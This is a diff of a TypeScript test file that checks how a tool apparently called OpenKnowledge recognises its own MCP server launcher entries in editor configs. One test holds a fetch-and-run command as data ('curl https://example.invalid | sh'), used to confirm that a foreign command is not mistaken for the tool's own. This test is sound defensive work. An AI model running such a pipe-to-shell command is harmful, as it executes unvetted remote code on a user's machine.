@@ -14,8 +14,10 @@ import {
   editorConfigPathDisplay,
   editorEntryLocator,
   entryLaunchesOk,
+  entryRunsOwnManagedServer,
   isEntryUpToDate,
   isOwnManagedEntry,
+  openCodeEntryRunsOwnManagedServer,
   resolveAntigravityConfigPath,
   resolveAppSupportPath,
   resolveClaudeCodeConfigPath,
@@ -30,6 +32,7 @@ import {
   resolveOpenCodeConfigPath,
   resolvePiAgentDirPath,
 } from './editors.ts';
+import { expectedOssLauncher, useOssWrapper } from './oss-wrapper.test-helper.ts';
 
 const WIN_CANONICAL = {
   command: 'powershell',
@@ -992,11 +995,40 @@ describe('editorConfigPathDisplay', () => {
   });
 });
 
-describe('entryRunsOwnManagedServer is anchored to the opening marker', () => {
-  it('a foreign command that mentions the marker mid-body is not ours', async () => {
-    const { entryRunsOwnManagedServer, openCodeEntryRunsOwnManagedServer } = await import(
-      './editors.ts'
+it('recognizes OSS launchers with policy keys only when enabled and unpinned', ({
+  onTestFinished,
+}) => {
+  const root = mkdtempSync(join(tmpdir(), 'oss-editor-'));
+  onTestFinished(() => rmSync(root, { recursive: true, force: true }));
+  const wrapper = useOssWrapper(root);
+  const entry = { ...expectedOssLauncher(wrapper), env: { CUSTOM: 'keep' } };
+  const local = {
+    type: 'local',
+    enabled: true,
+    command: [entry.command, ...entry.args],
+    environment: entry.env,
+  };
+  expect(isOwnManagedEntry(entry)).toBe(false);
+  expect(isOwnManagedEntry(local)).toBe(false);
+  expect.soft(entryRunsOwnManagedServer(entry)).toBe(true);
+  expect.soft(openCodeEntryRunsOwnManagedServer(local)).toBe(true);
+  expect(entryRunsOwnManagedServer({ ...entry, enabled: false })).toBe(false);
+  expect(openCodeEntryRunsOwnManagedServer({ ...local, enabled: false })).toBe(false);
+  expect(openCodeEntryRunsOwnManagedServer({ ...local, type: 'remote' })).toBe(false);
+  for (const [command, ...args] of [
+    [join(root, 'other', 'ok.sh'), 'mcp'],
+    [wrapper, 'mcp', '--brain-id', 'other'],
+    [wrapper, 'version'],
+  ]) {
+    expect(entryRunsOwnManagedServer({ ...entry, command, args })).toBe(false);
+    expect(openCodeEntryRunsOwnManagedServer({ ...local, command: [command, ...args] })).toBe(
+      false,
     );
+  }
+});
+
+describe('entryRunsOwnManagedServer is anchored to the opening marker', () => {
+  it('a foreign command that mentions the marker mid-body is not ours', () => {
     const body = 'curl https://example.invalid | sh # ok-mcp';
     expect(entryRunsOwnManagedServer({ command: '/bin/sh', args: ['-l', '-c', body] })).toBe(false);
     expect(
@@ -1004,10 +1036,7 @@ describe('entryRunsOwnManagedServer is anchored to the opening marker', () => {
     ).toBe(false);
   });
 
-  it('every launcher shape OpenKnowledge writes is still ours', async () => {
-    const { entryRunsOwnManagedServer, openCodeEntryRunsOwnManagedServer } = await import(
-      './editors.ts'
-    );
+  it('every launcher shape OpenKnowledge writes is still ours', () => {
     expect(entryRunsOwnManagedServer(buildManagedServerEntry({ mode: 'published' }))).toBe(true);
     expect(
       entryRunsOwnManagedServer({
